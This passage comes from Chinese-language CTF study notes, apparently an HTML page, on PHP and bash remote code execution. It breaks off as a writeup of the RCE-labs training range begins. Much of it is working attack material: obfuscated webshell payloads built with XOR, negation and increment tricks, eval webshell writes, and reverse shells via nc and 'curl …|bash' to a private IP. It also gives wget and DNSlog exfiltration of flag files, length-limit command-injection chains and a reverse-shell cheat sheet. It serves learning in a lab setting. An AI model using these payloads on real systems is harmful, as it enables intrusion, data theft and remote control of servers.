+</li>
+<li>
+<p><strong>在 PHP 代码里</strong>（即 <code>&lt;?php ... ?&gt;</code> 内部），<code>#</code> 是<strong>单行注释符</strong>，功能和 <code>//</code> 一样。</p>
+</li>
+<li><strong>如果 <code>#</code> 出现在字符串中</strong>（例如 <code>"#"</code>），或者出现在 PHP 之外的纯文本/HTML 中，它就只是一个<strong>==普通字符==</strong>。</li>
+<li><strong>当 PHP 通过 <code>shell_exec()</code>、<code>system()</code> 等将字符串传给 shell 时</strong>，<code>#</code> 的注释作用由 <strong>shell</strong> 解释，PHP 自己并不会把它当作注释（只是传递字符）。</li>
+</ul>
+<h2>URL编码</h2>
+<p><strong>浏览器</strong>进行URL 编码会将字符转换为可通过因特网传输的格式。</p>
+<p>由于 URL 常常会包含 <strong>ASCII 字符集外</strong>的字符，URL 必须转换为有效的 ASCII 格式。</p>
+<p>URL 编码使用 "%" 其后跟随两位的十六进制数来替换<strong>非 ASCII 字符</strong>。</p>
+<p>到服务器后还是会转换成<strong>==普通字符==</strong>的。</p>
+<p>除了特殊字符，一些有特殊意义的字符，如<code>&amp;</code>（参数分隔符），<code>+</code>（url中表示空格）最好也url编码一下</p>
+<p>url编码过程</p>
+<p>url <strong>get传递的参数</strong>或post<strong>请求体</strong>类型为<code>application/x-www-form-urlencoded</code>时，对参数里的特殊字符进行<strong>url编码</strong> （其他的保持不变） --&gt;  到服务器后会对整个参数进行url解码 --&gt;  结果是ASCII里的字符正常显示，URL编码的字符恢复</p>
+<p><strong>注意：对<code>+</code>进行URL解码会变成空格。</strong> 在某些payload中（如取反绕过），如果直接传入<code>+</code>，会导致payload失效——因为<code>+</code>被解码为空格。Burp会自动对汉字等非ASCII字符做url编码。</p>
+<pre><code class="language-php">&lt;?php
+$a = urlencode(&quot;你好&quot;);
+$b = urldecode(&quot;abc+$a&quot;);
+var_dump($b);
+</code></pre>
+<pre><code>string(10) &quot;abc 你好&quot;
+</code></pre>
+<h1>无参REC</h1>
+<p>只能输入<code>A()</code>或<code>A(B(C()))</code>这种形式，即函数不能带参数，称为无参命令执行。</p>
+<p>这种题目的做法基本上就是，利用超级全局变量来进行bypass，利用函数的嵌套的替代参数的出现。然后进行任意文件读取。</p>
+<pre><code>(';' === preg_replace('/[^\W]+\((?R)?\)/', '', $code))
+//(?R)表示整个正则表达式，[^\W]表示不是非单词字符 → 等价于 \w（字母、数字、下划线）
+</code></pre>
+<h2>array_rand()</h2>
+<p>这个会经常用到，作用是从数组中随机取出一个或多个单元</p>
+<h2>array_flip()</h2>
+<p>交换数组中的键和值</p>
+<h2>localeconv()</h2>
+<p><code>current(localeconv());</code>配合可以代替符号<code>.</code></p>
+<h2>getallheaders()</h2>
+<p>apache环境下，可以使用这个获取http头</p>
+<h2>get_defined_vars()</h2>
+<p>返回当前作用域中所有<strong>已定义变量</strong>的关联数组。</p>
+<p>如果写在函数或方法内部，则默认只返回该函数<strong>作用域内</strong>的局部变量；</p>
+<h2>getcwd()</h2>
+<p>获取当前目录</p>
+<h2>scandir()</h2>
+<p>读取目录</p>
+<h2>dirname()</h2>
+<p>跳到上一级目录</p>
+<h2>chdir()</h2>
+<p>修改当前目录</p>
+<h2>show_source()</h2>
+<p>对文件进行语法高亮显示</p>
+<p><a href="RCE/../output/RCE.html">相关博客</a></p>
+<h1>环境变量注入</h1>
+<h2>foreach</h2>
+<p>用于<strong>==遍历数组或对象==</strong></p>
+<pre><code class="language-php">$arr = ['a' =&gt; 1, 'b' =&gt; 2, 'c' =&gt; 3];
+
+//遍历键值对
+foreach ($arr as $key =&gt; $val) {
+    echo &quot;$key =&gt; $val\n&quot;;
+}   
+
+//遍历值
+foreach ($arr as $val) {
+    echo &quot;$val&quot;;
+}
+
+// 按引用修改原数组
+foreach ($arr as &amp;$val) {
+    $val *= 2;
+}
+unset($val); // 清除引用，避免后续意外修改
+</code></pre>
+<p>关于引用</p>
+<pre><code class="language-php">$a = 5;
+$b = &amp;$a;   // $b 成为 $a 的引用（别名）
+$b = 10;    // 直接修改，不需要任何“解引用”符号
+此时$a=10
+</code></pre>
+<h2>putenv</h2>
+<pre><code class="language-php">putenv(string $assignment): bool
+</code></pre>
+<p>是 PHP 中用于<strong>设置环境变量</strong>的函数</p>
+<p><strong><code>$assignment</code></strong>：形式为 <code>"NAME=value"</code> 的字符串，其中 <code>NAME</code> 是变量名，<code>value</code> 是要设置的值。</p>
+<p>示例</p>
+<pre><code class="language-php">putenv(&quot;DB_HOST=localhost&quot;);
+putenv(&quot;DEBUG_MODE=1&quot;);
+
+echo getenv(&quot;DB_HOST&quot;);   // 输出: localhost
+echo getenv(&quot;DEBUG_MODE&quot;); // 输出: 1
+</code></pre>
+<pre><code>foreach($_REQUEST['envs'] as $key =&gt; $val) {
+    putenv(&quot;{$key}={$val}&quot;);
+}
+
+</code></pre>
+<h1>文件写入导致的RCE</h1>
+<table>
+<thead>
+<tr>
+<th>函数</th>
+<th>说明</th>
+<th>示例代码</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>file_put_contents</code></td>
+<td>将字符串写入文件，如果文件不存在会尝试创建。适用于快速简单地写入数据到文件。</td>
+<td><code>file_put_contents('example.php', '&lt;?php eval($_GET[helloctf]); ?&gt;');</code></td>
+</tr>
+<tr>
+<td><code>fwrite/fputs</code></td>
+<td>向一个打开的文件流写入数据，适用于需要更细粒度的控制文件操作的场景。</td>
+<td><code>$fp = fopen('example.php', 'w'); fwrite($fp, '&lt;?php eval($_GET[helloctf]); ?&gt;'); fclose($fp);</code></td>
+</tr>
+<tr>
+<td><code>fprintf</code></td>
+<td>类似于 <code>fwrite</code>，但提供格式化功能，允许按照特定格式写入数据到文件流。适用于需要格式化写入的场景。</td>
+<td><code>$fp = fopen('example.php', 'w'); fprintf($fp, '&lt;?php eval($_GET[helloctf]); ?&gt;'); fclose($fp);</code></td>
+</tr>
+</tbody>
+</table>
+<h2>file_put_contents</h2>
+<pre><code class="language-php">file_put_contents(
+    string $filename,          // 文件路径
+    mixed  $data,              // 要写入的数据（字符串、数组或资源）
+): int|false
+</code></pre>
+<pre><code>
+function helloctf($code){
+    $code = &quot;file_put_contents(&quot;.$code.&quot;);&quot;;
+    eval($code);
+}
+</code></pre>
+<p>这时候我们传入<code>?c='a.php','&lt;?php @eval($_POST[s]); ?&gt;'</code></p>
+<p>就会创建一个a.php，内容为<code>&lt;?php @eval($_POST[s]); ?&gt;</code></p>
+<p>然后就可以RCE了</p>
+<h2>fopen</h2>
+<pre><code class="language-php">fopen(string $filename, string $mode): resource|false
+</code></pre>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">参数</th>
+<th style="text-align: left;">说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;"><code>$filename</code></td>
+<td style="text-align: left;">文件路径（支持本地文件、协议如 <code>http://</code>、<code>ftp://</code>，或 PHP 包装器如 <code>php://input</code>）</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$mode</code></td>
+<td style="text-align: left;">打开模式</td>
+</tr>
+</tbody>
+</table>
+<p>w是<strong>只写</strong>，如果文件已存在将会<strong>清空文件</strong></p>
+<p>如果成功：返回<strong>文件指针资源</strong> (<code>resource</code>)</p>
+<p>如果失败：返回false</p>
+<h2>fwrite/fputs</h2>
+<p>fputs是fwrite的别名，两者的功能<strong>完全一样</strong></p>
+<pre><code class="language-php">fwrite(resource $handle, string $data): int|false
+</code></pre>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">参数</th>
+<th style="text-align: left;">说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;"><code>$handle</code></td>
+<td style="text-align: left;">由 <code>fopen()</code> 或 <code>fsockopen()</code> 返回的文件系统指针（resource）</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$data</code></td>
+<td style="text-align: left;">要写入的字符串内容</td>
+</tr>
+</tbody>
+</table>
+<h2>fprintf</h2>
+<pre><code>fprintf(resource $handle, string $format, mixed ...$values): int|false
+</code></pre>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">参数</th>
+<th style="text-align: left;">说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;"><code>$handle</code></td>
+<td style="text-align: left;">由 <code>fopen()</code> 等返回的文件指针资源</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$format</code></td>
+<td style="text-align: left;">格式字符串（支持 <code>%s</code>、<code>%d</code>、<code>%f</code> 等占位符）</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$values</code></td>
+<td style="text-align: left;">要格式化的变量（数量需与占位符匹配）</td>
+</tr>
+</tbody>
+</table>
+<p>第二个参数可无</p>
+<pre><code class="language-php">fprintf($fp, '&lt;?php eval($_GET[helloctf]); ?&gt;');
+</code></pre>
+<h1>取反绕过</h1>
+<h2>动态调用</h2>
+<pre><code>('函数名')(参数)
+ //&quot;字符串&quot;(参数)
+</code></pre>
+<p>这是函数的<strong>动态调用</strong>；</p>
+<p>eval不是函数，是<strong>特殊语句</strong>。不能动态调用。</p>
+<p>例如将phpinfo取反后再url编码，再构造payload</p>
+<pre><code>?code=(~%8F%97%8F%96%91%99%90)();
+</code></pre>
+<p>url解码后的是取反过的，不可打印的字符，所以不会被检测到</p>
+<p>HTTP GET ，和POST参数本质上都会以“<strong>字符串</strong>”形式进入 PHP。</p>
+<h1>无字母数字RCE</h1>
+<p>PHP5中，assert()是一个函数，我们可以用$<em>=assert;$</em>()这样的形式来执行代码。但在PHP7中，assert()变成了一个和eval()一样的<strong>==语言结构==</strong>，不再支持上面那种调用方法。</p>
+<p>post参数进行url编码到服务器后也会解码</p>
+<p><strong>参数分隔符</strong>和get方法一样，也是<code>&amp;</code></p>
+<pre><code>if(preg_match(&quot;/[a-z0-9]/is&quot;, $code))
+</code></pre>
+<h2>异或拼接字符串</h2>
+<p>选择非字母数字的字符，通过<strong>异或成我们想要的字符</strong>，再<strong>拼接</strong>成payload，就可以绕过检测</p>
+<pre><code>&lt;?php
+echo &quot;5&quot;^&quot;Z&quot;;
+?&gt; //会输出o
+</code></pre>
+<pre><code>code=$_=('%D9'^'%AA').('%D3'^'%AA').('%D9'^'%AA').('%DE'^'%AA').('%CF'^'%AA').('%C7'^'%AA');$__='_'.('%AD'^'%FD').('%AF'^'%E0').('%AE'^'%FD').('%AB'^'%FF');$___=$$__;$_($___['_']);&amp;_=ls
+相当于system($_POST['_']);
+</code></pre>
+<h2>取反</h2>
+<pre><code>$_ = ~&quot;%9e%8c%8c%9a%8d%8b&quot;; $__ = ~&quot;%a0%af%b0%ac%ab&quot;;$___ = $$__;$_($___[_]);
+</code></pre>
+<pre><code>code=$_=~&quot;%8C%86%8C%8B%9A%92&quot;;$__=~&quot;%A0%AF%B0%AC%AB&quot;;$___=$$__;$_($___['_']);&amp;_=ls //相当于system($_POST['_']);
+</code></pre>
+<h2>汉字取反</h2>
+<p>对于一个汉字进行<code>~($x{0})</code>或<code>~($x{1})</code>或<code>~($x{2})</code>的操作，可以得到某个<code>字节数的</code>的字符值，我们就可以利用这一点构造出<code>webshell</code></p>
+<pre><code>&lt;?php
+$_=&quot;卢&quot;;
+print(~($_{1}));
+print(~&quot;\x8d&quot;); //对“卢”的utf—8编码下的第2个字节，再取反，得到r
+</code></pre>
+<pre><code>$_++;$__=&quot;区&quot;;$___=~($__{$_});$__=&quot;冰&quot;;$___.=~($__{$_});$__=&quot;医&quot;;$___.=~($__{$_});$__=&quot;勺&quot;;$___.=~($__{$_});$__=&quot;皮&quot;;$___.=~($__{$_});$__=&quot;和&quot;;$___.=~($__{$_});$____='_';$__=&quot;寸&quot;;$____.=~($__{$_});$__=&quot;小&quot;;$____.=~($__{$_});$__=&quot;欠&quot;;$____.=~($__{$_});$__=&quot;立&quot;;$____.=~($__{$_});$___(${$____}[_]);//相当于system($_POST[_]);
+</code></pre>
+<p>汉字属于非ascii字符，记得url编码</p>
+<p>其实burp会自动对汉字url编码，</p>
+<p>在url中，<code>+</code>表示空格（<code>+</code>url解码后是空格），如果直接传入<code>+</code>,导致payload失效</p>
+<h2>自增</h2>
+<p>在处理字符变量的算数运算时，<code>PHP</code>沿袭了<code>Perl</code>的习惯，而不是C语言的。在C语言中，它递增的是<code>ASCII值,a = 'Z'; a++;</code> 将把 <code>a</code> 变成 <code>'['</code>（<code>'Z'</code> 的 ASCII 值是 90，<code>'['</code> 的 ASCII 值是 91），而在Perl中， <code>$a = 'Z'; $a++;</code> 将把 <code>$a</code> 变成<code>'AA'</code>。注意字符变量只能递增，不能递减，并且只支持纯字母（a-z 和 A-Z）。递增或递减其他字符变量则无效，原字符串没有变化。</p>
+<p><img alt="image-20260529170032211" src="RCE/image-20260529170032211.png" /></p>
+<p>数组-&gt;字符串：
+在PHP中，<strong>非字符串</strong>是不能使用 . 符号进行拼接的，当你强制拼接时 <strong>PHP 会将非字符串转换为字符串</strong>：
+$_ = 1; var_dump($<em>); var_dump($</em>.'');
+这将会输出：int(1) string(1) "1"
+但如果 $_ 是一个数组，则会被强制转换为<strong>==字符串 Array==</strong> 而无视数组内容。
+所以 [].'' 表示在空数组后面拼接空字符串，PHP会优先转换类型，从而将<strong>数组转换为字符串 Array</strong>。</p>
+<p>字符串本质上是一个<strong>字符的有序序列</strong>，同C语言类似，你可以直接通过<strong>索引</strong>（或者说<strong>下标</strong>）的方式直接访问字符串中的字符</p>
+<pre><code class="language-php">$a=&quot;hello&quot;
+var_dump($a[2]);
+//会输出l
+</code></pre>
+<pre><code class="language-php">$_=[].'';$___=$_[$__];$__=$___;$_=$___;$___++;$___++;$___++;$___++;$___++;$___++;$___++;$___++;$___++;$___++;$___++;$___++;$___++;$___++;$___++;$___++;$___++;$___++;$__=$_;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$___.=$__;$__=$_;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$___.=$__;$__++;$___.=$__;$__=$_;$__++;$__++;$__++;$__++;$___.=$__;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$___.=$__;$____='_';$__=$_;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$____.=$__;$__=$_;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$__++;$____.=$__;$__++;$__++;$__++;$__++;$____.=$__;$__++;$____.=$__;$___($$____[_]); //相当于system($_POST[_])
+</code></pre>
+<blockquote>
+<p><a href="RCE/../output/无字母数字RCE(1).html">相关博客1</a></p>
+<p><a href="RCE/../output/无字母数字RCE(2).html">相关博客2</a></p>
+</blockquote>
+<h1>基于bash的无字母命令执行</h1>
+<h2>八进制</h2>
+<p><strong>脚本：</strong></p>
+<blockquote>
+<p><a href="https://probiusofficial.github.io/bashFuck/">BashFuck Payload Generator</a></p>
+<p><a href="RCE\exp.php">本地脚本</a></p>
+</blockquote>
+<p>如 <code>ls</code> 可以通过 <code>$'\154\163'</code> 的方式进行执行。</p>
+<pre><code class="language-php">if(preg_match(&quot;/[A-Za-z\&quot;%*+,-.\/:;=&gt;?@[\]^`|]/&quot;, $cmd)){
+        die(&quot;WAF!&quot;);
+    }
+    system($cmd);
+</code></pre>
+<h1>nc 和 ncat</h1>
+<p><code>nc</code>（Netcat）和 <code>ncat</code> 都是 Linux 中非常经典的网络工具，被称为<strong>网络瑞士军刀</strong>。它们可以建立 TCP/UDP 连接、监听端口、收发数据、调试网络服务等。</p>
+<p><code>ncat</code> 基本语法和 <code>nc</code> 一样。</p>
+<pre><code>nc [选项] 主机 端口   //nc连接
+nc -l 端口            //监听一个端口，相当于在本地开启一个TCP服务
+</code></pre>
+<h3>文件外带</h3>
+<pre><code>ncat -l 7777 &lt;/tmp/flag.txt &amp; ncat localhost 7777
+//一有人连上tcp服务就把/tmp/flag.txt的内容发出去
+</code></pre>
+<p><code>&amp;</code> 表示后台运行，不然shell会一直卡在监听那里。</p>
+<h3>反弹shell</h3>
+<pre><code>nc 192.168.32.243 7777 -e /bin/bash
+</code></pre>
+<p><code>-e</code>（execute）参数会让 <code>nc</code> 执行指定程序，并把该程序的标准输入、标准输出和标准错误连接到网络。</p>
+<h3>带超时的文件外带</h3>
+<pre><code>nc -l -p 7777 &lt;/tmp/flag.txt &amp; nc -w 1 localhost 7777
+</code></pre>
+<p><code>-w 1</code> 表示一秒内没有新的数据就退出，否则可能会一直等待导致504。</p>
+<h1>curl</h1>
+<p><code>curl</code>（Client URL）是 Linux/Unix 中最常用的网络工具之一，用于<strong>向服务器发送请求并接收响应</strong>。它支持 HTTP、HTTPS、FTP、SFTP、SMTP、LDAP 等几十种协议。它会将响应输出到终端。</p>
+<pre><code>curl file:///flag.txt    //用file协议查看本地文件
+</code></pre>
+<h1>wget</h1>
+<p><code>wget</code>（<strong>World Wide Web Get</strong>）是 Linux 中最常用的<strong>命令行下载工具</strong>之一，可以通过 HTTP、HTTPS、FTP 等协议从网络下载文件。支持断点续传、后台下载、镜像网站、递归下载等功能。</p>
+<h3>外带数据</h3>
+<pre><code>wget -o /var/www/html/1.txt `cat /tmp/flag.txt`.baidu.com
+//wget -o 保存日志到指定文件
+//var/www/html是web服务器的根目录，该目录下的文件可以通过http访问
+</code></pre>
+<h1>grep</h1>
+<pre><code>grep 关键词 文件名（在文件中查找包含关键词的行）
+</code></pre>
+<pre><code>grep flag /tmp/flag.txt
+</code></pre>
+<h1>base64</h1>
+<p><code>base64 filename</code>（对文件内容做 Base64 编码）或 <code>base64 -d filename</code>（对 Base64 格式数据解码）。</p>
+<pre><code>base64 /tmp/flag.txt | base64 -d
+</code></pre>
+<h1>dir</h1>
+<p>列出目录内容（与 ls 类似，但输出格式不同） dir /</p>
+<h1>rev</h1>
+<p>将每一行字符反转</p>
+<pre><code class="language-HTML">rev /flag       # 输出反转后的 flag
+rev /flag | rev # 再反转一次，得到原始 flag
+</code></pre>
+<h1>nl</h1>
+<p>nl  带行号输出文件内容</p>
+<h1>od</h1>
+<p>8进制输出：</p>
+<h1>xxd</h1>
+<p>16进制输出：</p>
+<pre><code>xxd /tmp/flag.txt
+</code></pre>
+<h1>strings</h1>
+<p>显示文件中的可打印字符串：</p>
+<pre><code>strings /tmp/flag.txt
+</code></pre>
+<h1>无回显：</h1>
+<h2>Dnslog</h2>
+<p>没有回显的时候可以用 DNS 外带：</p>
+<pre><code>`base64 /tmp/flag.txt`.jqlew7.ceye.io
+</code></pre>
+<h2>tee</h2>
+<p>用于无回显时把结果存下来</p>
+<pre><code>cat /flag | tee /var/www/html/1.txt
+然后直接访问 http://target.com/1.txt 读取结果
+</code></pre>
+<h1>长度限制7字符</h1>
+<pre><code class="language-php">if(isset($_GET[1]) &amp;&amp; strlen($_GET[1]) &lt; 8){
+    echo strlen($_GET[1]);
+    echo '&lt;hr/&gt;';
+    echo shell_exec($_GET[1]);
+}else{
+    exit('too long');
+}
+</code></pre>
+<p>可以用通配符绕过：</p>
+<pre><code>cat /f*
+</code></pre>
+<p>如果没有 echo，且 flag 在当前目录，可以用 nc 反弹 shell：</p>
+<pre><code>cat flag|nc 192.168.32.243 7777
+</code></pre>
+<h3>ls -t 写文件技巧</h3>
+<pre><code>ls -t&gt;a
+
+cat /tmp/flag.txt
+
+echo Y2F0IC90bXAvZmxhZy50eHQK|base64 -d&gt;b
+
+base64 -d&lt;a|sh
+
+
+&gt;-d\&gt;b
+&gt;64\ \\
+&gt;base\\
+&gt;QK\|\\
+&gt;50eH\\
+&gt;xhZy\\
+&gt;AvZm\\
+&gt;90bX\\
+&gt;F0IC\\
+&gt;\ Y2\\
+&gt;echo\\
+ls -t&gt;a
+sh a
+sh b
+</code></pre>
+<h1>长度限制5字符</h1>
+<pre><code class="language-php">$sandbox = '/www/sandbox/' . md5(&quot;orange&quot; . $_SERVER['REMOTE_ADDR']);
+@mkdir($sandbox);
+@chdir($sandbox);
+if (isset($_GET['cmd']) &amp;&amp; strlen($_GET['cmd']) &lt;= 5) {
+    @exec($_GET['cmd']);
+} else if (isset($_GET['reset'])) {
+    @exec('/bin/rm -rf ' . $sandbox);
+}
+</code></pre>
+<h3>步骤</h3>
+<p><strong>1. 构造 <code>ls -t&gt;b</code></strong></p>
+<p>1) <code>&gt;ls</code>
+2) <code>ls&gt;a</code>
+3) <code>&gt;\&gt;b</code>
+4) <code>&gt;-t\\</code>
+5) <code>&gt;\ \\</code>
+6) <code>ls&gt;&gt;a</code>
+7) <code>sh a</code></p>
+<p><strong>2. 分解命令，创造文件</strong></p>
+<pre><code>curl 192.168.32.243|bash
+</code></pre>
+<p>从 192.168.32.243 下载 index.php 再 bash 执行。</p>
+<p><strong>3. 执行脚本 <code>sh b</code></strong></p>
+<p>kali 虚拟机上打开 www 服务：</p>
+<pre><code>python -m http.server 80
+</code></pre>
+<p>编辑 index.php 内容为 <code>nc 192.168.32.243 7777 -e /bin/bash</code></p>
+<p>并监听端口 7777：</p>
+<pre><code>nc -lvp 7777
+</code></pre>
+<p><a href="RCE\poc\5长度POC.py">脚本</a></p>
+<h1>长度限制4字符</h1>
+<p>和上面方法基本一样，主要区别在构造 <code>ls -t&gt;b</code> 上。</p>
+<ul>
+<li><code>dir</code> 的作用和 <code>ls</code> 基本相同</li>
+<li><code>*</code> 通配符可以匹配文件名</li>
+</ul>
+<p><img alt="image-20260711210842468" src="RCE/image-20260711210842468.png" /></p>
+<pre><code>    &quot;&gt;g\;&quot;,
+    &quot;&gt;g\&gt;&quot;,
+    &quot;&gt;ht-&quot;,    //本来构造的是ls -t&gt;b，但是为了排序加上参数h后，ls -th&gt;b也不影响
+    &quot;&gt;sl&quot;,
+    &quot;&gt;dir&quot;,
+    &quot;*&gt;v&quot;,    //相当于dir&gt;v
+    &quot;&gt;rev&quot;,
+    &quot;*v&gt;x&quot;   //相当于rev v&gt;x,*v匹配的是rev和v
+</code></pre>
+<p><a href="RCE\poc\4长度POC.py">脚本</a></p>
+<h1>SUID提权</h1>
+<pre><code class="language-shell">find / -perm -u=s -type f 2&gt;/dev/null
+</code></pre>
+<p>是一个非常经典的<strong>查找 SUID 文件</strong>的命令</p>
+<p><code>-perm -u=s</code> 表示“匹配所有设置了 <code>u+s</code> 权限位的文件</p>
+<h2>/bin/date</h2>
+<pre><code class="language-shell">/bin/date -f /ffll444aaggg &gt; dateflag.txt 2&gt;&amp;1
+</code></pre>
+<p>用/bin/date代替root读取文件</p>
+<p><code>-f</code> 表示把ffll444aaggg当成”日期文件来读“</p>
+<p><code>2&gt;&amp;1</code> 表示把报错输出也并到同一个文件里</p>
+<h1>常见攻击链总结</h1>
+<table>
+<thead>
+<tr>
+<th>入口</th>
+<th>链</th>
+<th>终点</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>文件包含(LFI)</td>
+<td>→ php://filter 读源码 → 找到数据库密码/密钥</td>
+<td>敏感信息泄露</td>
+</tr>
+<tr>
+<td>文件包含(LFI)</td>
+<td>→ 日志包含 / session包含 → 写入webshell</td>
+<td>RCE</td>
+</tr>
+<tr>
+<td>文件包含(LFI)</td>
+<td>→ php://input (allow_url_include=On) → 直接执行POST中的PHP代码</td>
+<td>RCE</td>
+</tr>
+<tr>
+<td>命令注入</td>
+<td>→ 反弹shell → 获得交互式终端</td>
+<td>RCE</td>
+</tr>
+<tr>
+<td>命令注入</td>
+<td>→ curl/wget外带数据 → 无回显场景获取flag</td>
+<td>数据泄露</td>
+</tr>
+<tr>
+<td>任意文件写入</td>
+<td>→ 写webshell → 蚁剑/冰蝎连接</td>
+<td>RCE</td>
+</tr>
+<tr>
+<td>eval()</td>
+<td>→ 一句话木马 → 写入文件 → 连接webshell</td>
+<td>RCE</td>
+</tr>
+<tr>
+<td>文件上传</td>
+<td>→ 上传 .php/.phtml/.pht → 直接执行</td>
+<td>RCE</td>
+</tr>
+<tr>
+<td>无参RCE</td>
+<td>→ 利用全局变量 + 函数嵌套 → 任意文件读取</td>
+<td>敏感信息泄露</td>
+</tr>
+</tbody>
+</table>
+<h1>常用命令速查</h1>
+<table>
+<thead>
+<tr>
+<th>目的</th>
+<th>命令</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>查找flag文件</td>
+<td><code>find / -name "*flag*" 2&gt;/dev/null</code></td>
+</tr>
+<tr>
+<td>查找suid文件</td>
+<td><code>find / -perm -u=s -type f 2&gt;/dev/null</code></td>
+</tr>
+<tr>
+<td>列目录</td>
+<td><code>ls -la</code></td>
+</tr>
+<tr>
+<td>读文件</td>
+<td><code>cat</code>、<code>tac</code>、<code>more</code>、<code>less</code>、<code>head</code>、<code>tail</code>、<code>nl</code>、<code>dd</code></td>
+</tr>
+<tr>
+<td>反弹shell</td>
+<td><code>nc 192.168.x.x 7777 -e /bin/bash</code></td>
+</tr>
+<tr>
+<td>Python伪终端</td>
+<td><code>python3 -c 'import pty;pty.spawn("/bin/bash")'</code></td>
+</tr>
+<tr>
+<td>查看进程</td>
+<td><code>ps aux</code></td>
+</tr>
+<tr>
+<td>查看网络</td>
+<td><code>netstat -antp</code>、<code>ss -tlnp</code></td>
+</tr>
+<tr>
+<td>下载文件</td>
+<td><code>wget</code>、<code>curl -O</code></td>
+</tr>
+<tr>
+<td>编码</td>
+<td><code>base64</code>、<code>xxd</code></td>
+</tr>
+<tr>
+<td>搜字符串</td>
+<td><code>grep -r "flag" /var/www/html/</code></td>
+</tr>
+</tbody>
+</table>
+            </div>
+        </section>
+        <section id="src-1">
+            <h2 class="board-src-title">RCE-labs 靶场 28 关详细 Writeup</h2>
+            <p class="board-src-note">Level 0 ~ Level 27 源码 + 解题 + 详解</p>
+            <div class="content md-body">
+<h1>RCE-labs 靶场 — 详细学习笔记</h1>
+<blockquote>
+<p>靶场：<a href="https://github.com/ProbiusOfficial/RCE-labs">RCE-labs</a> | hello-ctf.com 基础靶场计划
+共 28 个关卡 (Level 0 ~ Level 27)，系统覆盖命令执行、代码执行、各类 RCE 绕过技巧与 PHP 特性利用</p>
+</blockquote>
+<hr />
+<h2>目录</h2>
+<ul>
+<li><a href="#level-0">Level 0: 代码执行 &amp; 命令执行基础</a></li>
+<li><a href="#level-1">Level 1: 一句话木马和代码执行</a></li>
+<li><a href="#level-2">Level 2: PHP 代码执行函数</a></li>
+<li><a href="#level-3">Level 3: 命令执行</a></li>
+<li><a href="#level-4">Level 4: Shell 运算符</a></li>
+<li><a href="#level-5">Level 5: 黑名单式过滤</a></li>
+<li><a href="#level-6">Level 6: 通配符匹配绕过</a></li>
+<li><a href="#level-7">Level 7: 空格过滤</a></li>
+<li><a href="#level-8">Level 8: 文件描述符和重定向</a></li>
+<li><a href="#level-9">Level 9: 无字母命令执行_八进制转义</a></li>
+<li><a href="#level-10">Level 10: 无字母命令执行_二进制整数替换</a></li>
+<li><a href="#level-11">Level 11: 数字1的特殊变量替换</a></li>
+<li><a href="#level-12">Level 12: 数字0的特殊变量替换</a></li>
+<li><a href="#level-13">Level 13: 特殊扩展替换任意数字</a></li>
+<li><a href="#level-14">Level 14: 7字符长度限制 RCE</a></li>
+<li><a href="#level-15">Level 15: 5字符长度限制 RCE</a></li>
+<li><a href="#level-16">Level 16: 4字符长度限制 RCE</a></li>
+<li><a href="#level-17">Level 17: PHP 命令执行函数</a></li>
+<li><a href="#level-18">Level 18: 环境变量注入</a></li>
+<li><a href="#level-19">Level 19: 文件写入导致的 RCE</a></li>
+<li><a href="#level-20">Level 20: 文件上传导致的 RCE</a></li>
+<li><a href="#level-21">Level 21: 文件包含导致的 RCE</a></li>
+<li><a href="#level-22">Level 22: PHP 动态调用</a></li>
+<li><a href="#level-23">Level 23: PHP 自增构造</a></li>
+<li><a href="#level-24">Level 24: 无参命令执行</a></li>
+<li><a href="#level-25">Level 25: 取反绕过</a></li>
+<li><a href="#level-26">Level 26: 无字母数字的代码执行</a></li>
+<li><a href="#level-27">Level 27: 模板注入 (Smarty SSTI)</a></li>
+<li><a href="#附录">附录: 速查表汇总</a></li>
+</ul>
+<hr />
+<h2><a id="level-0"></a>Level 0 — 代码执行 &amp; 命令执行</h2>
+<h3>源码</h3>
+<pre><code class="language-php">// index.php
+&lt;?php
+include (&quot;get_flag.php&quot;);
+
+$code = &quot;include('flag.php');echo 'This will get the flag by eval PHP code: '.\$flag;&quot;;
+$bash = &quot;echo 'This will get the flag by Linux bash command - cat /flag: ';cat /flag&quot;;
+
+eval($code);        // 代码执行
+echo &quot;&lt;br&gt;&quot;;
+system($bash);      // 命令执行
+highlight_file(__FILE__);
+?&gt;
+</code></pre>
+<pre><code class="language-php">// get_flag.php
+&lt;?php
+$file_path = &quot;/flag&quot;;
+if (file_exists($file_path)) {
+    $flag = file_get_contents($file_path);
+} else {
+    $flag = &quot;HelloCTF{Default_Flag}&quot;;
+}
+$flag_php = &quot;&lt;?php \$flag = \&quot;$flag\&quot;; ?&gt;&quot;;
+file_put_contents(&quot;flag.php&quot;, $flag_php);
+?&gt;
+</code></pre>
+<h3>核心概念</h3>
+<p>这是整个靶场的基础概念关，打开页面即可看到 flag。重点在于理解三个核心术语的区别：</p>
+<table>
+<thead>
+<tr>
+<th>术语</th>
+<th>全称</th>
+<th>含义</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>ACE</strong></td>
+<td>Arbitrary Code Execution</td>
+<td>攻击者在目标机器上运行任意代码/命令的能力的总称</td>
+</tr>
+<tr>
+<td><strong>RCE</strong></td>
+<td>Remote Code Execution</td>
+<td>通过网络远程触发的 ACE</td>
+</tr>
+<tr>
+<td><strong>命令执行</strong></td>
